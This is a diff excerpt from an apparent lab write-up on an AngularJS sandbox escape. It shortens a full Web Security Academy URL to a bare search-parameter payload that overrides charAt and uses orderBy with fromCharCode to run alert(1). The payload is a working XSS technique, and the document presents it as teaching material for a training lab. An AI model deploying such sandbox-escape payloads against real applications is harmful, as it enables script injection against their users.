@@ -335,12 +335,10 @@ This constructs the required expression without quotation marks.
 
 The complete payload combines the prototype modification with the `orderBy` expression.
 
-Replace `YOUR-LAB-ID` with your actual lab identifier.
-
-### Payload URL
+### Payload 
 
 ```text
-https://YOUR-LAB-ID.web-security-academy.net/?search=1&toString().constructor.prototype.charAt%3d[].join;[1]|orderBy:toString().constructor.fromCharCode(120,61,97,108,101,114,116,40,49,41)=1
+1&toString().constructor.prototype.charAt=[].join;[1]|orderBy:toString().constructor.fromCharCode(120,61,97,108,101,114,116,40,49,41)=1
 ```
 
 ### Payload Breakdown
